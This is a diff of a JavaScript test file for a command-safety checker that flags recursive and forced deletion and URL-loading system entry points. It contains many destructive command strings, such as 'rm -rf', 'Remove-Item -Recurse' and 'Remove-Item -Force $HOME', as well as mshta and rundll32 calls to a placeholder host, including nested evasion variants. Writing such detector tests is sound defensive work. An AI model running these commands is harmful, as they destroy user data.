@@ -30,8 +30,8 @@ test('包装无执行标志/内层无法提取时，后续 &&、|、& 命令仍�
     'powershell -Command powershell -Command powershell -Command powershell -Command "echo" & rm -rf /probe',
     'H1',
   );
-  // 内层无法归一不假报 H1：没有独立命令承接时仍交审查。
-  assert.equal(hard('powershell -NoProfile rm -rf /probe'), undefined);
+  // 能提取出隐式命令时检查所有命令族；没有执行标志的 bash 不猜测内层。
+  expectRule('powershell -NoProfile rm -rf /probe', 'H1');
   assert.equal(hard('bash -oc \'rm -rf /probe\''), undefined);
 });
 
@@ -165,4 +165,189 @@ test('H3：同一命令/包装内层的入口与 URL 仍命中（含深包装与
   );
   // 命令文本内部的说明文字仍随整段文本过检（需求 §10 H1 尾段边界）。
   expectRule('git commit -m "docs: mshta https://probe.example"', 'H3');
+});
+
+// ── 6. 脚本块与子表达式边界不依赖空格（ISS-661）──────────────────────────────
+//
+// 块边界只分隔本层命令。表达式作为一个动态实参，内部命令仍须逐条检查。
+for (const target of ['(Resolve-Path ${item} | Select-Object Path)', '$(if ($ok) { $a } else { $b })',
+  '@(Get-Item $a; Get-Item $b)', '$(Get-Item ($a | Select-Object -First 1)\n$b)']) {
+  test(`嵌套目标：${target}`, () => {
+    for (const [flag, expected] of [['-Recurse', 'H1'], ['-Force', 'H2']]) {
+      const action = `Remove-Item -LiteralPath ${target} ${flag}`;
+      for (const cmd of [action, `Remove-Item ${flag} ${target}`, `& {${action}}`, `pwsh -Command '${action}'`,
+        `powershell -NoProfile ${action}`, `git commit -m "说明： ${action}"`]) expectRule(cmd, expected);
+    }
+    expectRule(`Remove-Item -Filter ${target} -Force ./literal`, undefined);
+    expectRule(`Remove-Item ${target}; Get-ChildItem -Recurse`, undefined);
+    expectRule(`Remove-Item ${target} -Force:\${false}`, undefined);
+  });
+}
+
+test('结构复核：Bash 花括号列表属于同一个目标位置，后置标志仍属于原命令', () => {
+  for (const target of ['{a,b}', './{a,b}.tmp', './{a,{b,c}}', './{1..4}', '{"a b",c}', '{item,"x;y"}', '{a\\ b,c}', '{"a } b",b}']) {
+    expectRule(`bash -c 'rm ${target} -rf'`, 'H1');
+    expectRule(`rm ${target} --recursive --force`, 'H1');
+    expectRule(`rm ${target} -f`, undefined);
+    expectRule(`rm ${target}; echo -rf`, undefined);
+  }
+  expectRule('rm {$x,y} -f', 'H2');
+  expectRule('if ($ok) {Remove-Item a} else {Get-ChildItem -Recurse}', undefined);
+});
+for (const flag of ['-Recurse', '-Force']) {
+  test(`结构复核：${flag} 的括号真值和假值`, () => {
+    for (const literal of ['$true', '${true}', '1', '(( $TRUE ))']) {
+      expectRule(`Remove-Item $target ${flag}:(${literal})`, flag === '-Recurse' ? 'H1' : 'H2');
+    }
+    for (const literal of ['$false', '${false}', '0', '(( $FALSE ))']) expectRule(`Remove-Item $target ${flag}:(${literal})`, undefined);
+    expectRule(`Remove-Item $target ${flag}:($false; $true)`, undefined);
+    expectRule('Remove-Item -Force ($true)', 'H2');
+  });
+}
+
+test('内外命令及说明文字互不借用开关和网址，但内层自身仍受检查', () => {
+  for (const text of ['Remove-Item (Get-ChildItem -Recurse)', 'Remove-Item $(Get-Item $x -Force)',
+    'Write-Host "Remove-Item $x; Get-Item -Force"', 'mshta local.hta $(Write-Host https://test.invalid)',
+    'Write-Output (mshta local.hta) https://test.invalid', 'Remove-Item -Force "a b -Recurse"']) expectRule(text, undefined);
+  expectRule('Write-Output $(if ($ok) {Remove-Item $x -Force})', 'H2');
+  expectRule('pwsh -Command "Remove-Item (Get-Item `"my file`" | Select-Object Path) -Recurse"', 'H1');
+  expectRule('Write-Host "(rm -rf)"', 'H1');
+  expectRule('Write-Output (mshta https://test.invalid)', 'H3');
+  expectRule('mshta ("https://test.invalid")', 'H3');
+});
+
+test('块边界规范化不越过引号、路径与参数值', () => {
+  // 引号内的花括号是字面量（路径里的 `{-Recurse}` 不是开关）。
+  assert.equal(hard('Remove-Item "C:\\a\\{-Recurse}\\file.txt"'), undefined);
+  // PowerShell 取值参数的值不是开关。
+  assert.equal(hard('Remove-Item -Filter "-r" C:\\a\\file.txt'), undefined);
+  expectRule('Write-Host "(rm -rf C:\\a)"', 'H1');
+  // H3 的入口与地址必须在同一个脚本块段里。
+  assert.equal(hard('if ($true) {mshta x} else {Write-Output https://probe.example}'), undefined);
+  // `find … {} +` 的占位花括号不影响无删除动词的语句。
+  assert.equal(hard('$x = $(find /etc -exec chmod 777 {} +)'), undefined);
+  // 引号内的命令文本仍随命令文本过检（需求 §10）。
+  expectRule('git commit -m "{Remove-Item -Recurse C:\\probe}"', 'H1');
+});
+
+test('分支边界：一个分支的旗标不借给另一分支的删除动词', () => {
+  // 设计 alpha9 §0 A'：`if` 分支删除、`else` 分支只列举时，`-Recurse` 属于 `Get-ChildItem`，
+  // 不能据此把删除判成 H1。
+  assert.equal(hard('if ($true) {Remove-Item C:\\a} else {Get-ChildItem -Recurse C:\\b}'), undefined);
+  assert.equal(hard('if ($x) {Get-ChildItem -Recurse C:\\b} else {Remove-Item C:\\a}'), undefined);
+  // 删除语句自带旗标时仍命中。
+  expectRule('if ($true) {Remove-Item -Recurse C:\\a} else {Get-ChildItem C:\\b}', 'H1');
+  expectRule('if ($x) {Get-ChildItem C:\\b} else {Remove-Item -Recurse C:\\a}', 'H1');
+});
+
+test('H1：块起始/结束符紧贴删除命令仍命中', () => {
+  expectRule('if ($true) {Remove-Item -Recurse C:\\probe\\sample}', 'H1');
+  expectRule('if($true){Remove-Item -Recurse C:\\probe\\sample}', 'H1');
+  expectRule('& {Remove-Item -Recurse C:\\probe\\sample}', 'H1');
+  expectRule('. {Remove-Item -Recurse C:\\probe\\sample}', 'H1');
+  expectRule('try {Remove-Item -Recurse C:\\probe\\sample} finally {}', 'H1');
+  expectRule('Get-ChildItem C:\\probe | ForEach-Object {Remove-Item -Recurse $_.FullName}', 'H1');
+  expectRule('& {rm -r C:\\probe\\sample}', 'H1');
+  expectRule('if ($true) {rm -rf /probe/sample}', 'H1');
+  expectRule('if ($true) {del /f C:\\probe\\sample}', 'H1');
+  expectRule('if ($true) {rd /s /q C:\\probe\\sample}', 'H1');
+  expectRule('{Remove-Item -Recurse C:\\probe\\sample}', 'H1');
+  expectRule('(Remove-Item -Recurse C:\\probe\\sample)', 'H1');
+  // 子表达式与数组子表达式同属块起始，不能因 `$(`／`@(` 前缀认不出删除动词。
+  expectRule('$(Remove-Item -Recurse C:\\probe\\sample)', 'H1');
+  expectRule('@(Remove-Item -Recurse C:\\probe\\sample)', 'H1');
+  expectRule('$({Remove-Item -Recurse C:\\probe\\sample})', 'H1');
+  expectRule('if ($true) {$(Remove-Item -Recurse C:\\probe\\sample)}', 'H1');
+  // 命令文本内部的引号文字仍过检：块符在引号内也分隔。
+  expectRule('git commit -m "{Remove-Item -Recurse C:\\probe}"', 'H1');
+});
+
+test('H2：块内强制/递归删除的动态目标仍命中', () => {
+  expectRule('if ($true) {Remove-Item -Force $victim}', 'H2');
+  expectRule('if ($true) {Remove-Item -Force $HOME}', 'H2');
+  expectRule('if ($true) {rm -f $victim}', 'H2');
+  expectRule('if ($true) {rd /s %TEMP%}', 'H2');
+  // `rm -rf` 自身已属 H1 形态（递归+强制），动态目标不改变命中规则。
+  expectRule('if ($true) {rm -rf $dir}', 'H1');
+});
+
+test('括号/子表达式末尾的旗标紧贴闭合符仍命中', () => {
+  // 旗标写在目标之后、紧贴 `)`：按空白切词会把 `-Recurse)` 当成一个词，旗标识别前
+  // 要剥掉尾部闭合符与语句标点，不能因此漏判 H1/H2。
+  expectRule('$(Remove-Item C:\\x -Recurse)', 'H1');
+  expectRule('(Remove-Item C:\\x -Recurse)', 'H1');
+  expectRule('@(Remove-Item C:\\x -Recurse)', 'H1');
+  expectRule('(rm /tmp/x -rf)', 'H1');
+  expectRule('(del C:\\x /f)', 'H1');
+  expectRule('(rd C:\\x /s /q)', 'H1');
+  expectRule('$(Remove-Item $victim -Force)', 'H2');
+  // 非删除命令与纯文字里的括号末尾词不因此被误拦。
+  assert.equal(hard('(Get-ChildItem C:\\probe -Recurse)'), undefined);
+  expectRule('Write-Output "(rm -rf C:\\probe)"', 'H1');
+});
+
+test('脚本转义与语句拆分用同一引号态，尾反斜杠不吞闭合引号', () => {
+  // 双引号里只认反引号转义；反斜杠结尾的 Windows 路径不能把闭合引号吃掉。
+  expectRule('if (Test-Path "C:\\temp\\") {Remove-Item C:\\x -Recurse}', 'H1');
+  expectRule('Remove-Item "C:\\temp\\" -Recurse', 'H1');
+  expectRule('if (Test-Path "C:\\temp\\`"x\\") {Remove-Item C:\\x -Recurse}', 'H1');
+  // 未闭合引号到末尾仍按一段处理，不把后面的删除命令漏掉。
+  expectRule('Write-Host "C:\\temp\\ ; Remove-Item C:\\x -Recurse', 'H1');
+  assert.equal(hard('Remove-Item "C:\\temp\\"'), undefined, '正常单文件删除不被误伤');
+  assert.equal(hard('Remove-Item "C:\\temp"\n'), undefined);
+});
+
+test('括号/子表达式与赋值前缀里的删除动词仍命中', () => {
+  expectRule('Write-Host "$(Remove-Item -Recurse C:\\probe\\sample)"', 'H1');
+  expectRule('echo "$(rm -rf /probe)"', 'H1');
+  expectRule('($(Remove-Item -Recurse C:\\probe\\sample))', 'H1');
+  expectRule('$null=$(Remove-Item -Recurse C:\\probe\\sample)', 'H1');
+  expectRule('if ($true) {Write-Host "$(Remove-Item -Recurse C:\\probe)"}', 'H1');
+  // 子表达式末尾的成员访问与无空白重定向不能挡住旗标。
+  expectRule('(Remove-Item C:\\x -Recurse).Count', 'H1');
+  expectRule('Remove-Item C:\\x -Recurse>$null', 'H1');
+  expectRule('del C:\\x /f>nul', 'H1');
+  // 引号包住的开关名仍是参数值/目标名，不是启用的开关。
+  assert.equal(hard('(Remove-Item C:\\a -Filter "-Recurse")'), undefined);
+  assert.equal(hard('(Remove-Item "-Recurse")'), undefined);
+  expectRule('Write-Output "(rm -rf C:\\probe)"', 'H1');
+});
+
+test('文件名以 .成员 形式结尾时不当成成员访问剥离，不误直拒', () => {
+  assert.equal(hard('del /f.log'), undefined, 'del 的 /f.log 是文件名');
+  assert.equal(hard('rd /sq.bak'), undefined, 'rd 的 /sq.bak 是文件名');
+  assert.equal(hard('rm -rf.log'), undefined, 'rm 的 -rf.log 是文件名');
+  assert.equal(hard('Remove-Item C:\\x -Recurse.log'), undefined, 'PowerShell 参数值可带扩展名');
+  // 只有 )／] 后的成员访问才剥离；原有真实命中不受影响。
+  expectRule('(Remove-Item C:\\x -Recurse).Count', 'H1');
+  expectRule('del C:\\x /f>nul', 'H1');
+});
+
+test('引号内的转义引号不使块边界错位', () => {
+  // PowerShell 反引号转义：`"a`"b"` 里的 `"` 不结束引号态，后面的 `{…}` 仍是块边界；
+  // 块尾删除命令的旗标不能因引号态错位粘在 `}` 上而漏判。
+  expectRule('if (Test-Path "a`"b") {Remove-Item C:\\x -Recurse}', 'H1');
+  // 转义引号所在字符串本身不构成删除命令。
+  assert.equal(hard('Write-Output "a`"b"'), undefined);
+});
+
+test('H3：块内加载网址的系统入口仍命中', () => {
+  expectRule('if ($true) {mshta https://probe.example}', 'H3');
+  expectRule('& {mshta https://probe.example}', 'H3');
+  expectRule('if ($true) {rundll32 url.dll,FileProtocolHandler https://probe.example}', 'H3');
+});
+
+test('包装内层紧贴块符同样命中', () => {
+  expectRule('pwsh -Command "& {Remove-Item -Recurse C:\\probe\\sample}"', 'H1');
+  expectRule('cmd /c pwsh -Command "& {Remove-Item -Recurse C:\\probe\\sample}"', 'H1');
+  expectRule('pwsh -Command "if ($true) {Remove-Item -Force $victim}"', 'H2');
+  expectRule('pwsh -Command "& {mshta https://probe.example}"', 'H3');
+});
+
+test('结构符规范不把无害命令误拦', () => {
+  assert.equal(hard('if ($true) { Write-Output "ok" }'), undefined);
+  assert.equal(hard('Get-ChildItem C:\\probe | Select-Object Name'), undefined);
+  assert.equal(hard('Write-Host "(rm -f sample.txt)"'), undefined);
+  assert.equal(hard("git commit -m \"fix {formatter} and {parser}\""), undefined);
+  assert.equal(hard('$items = @(1, 2, 3); Write-Output $items'), undefined);
 });
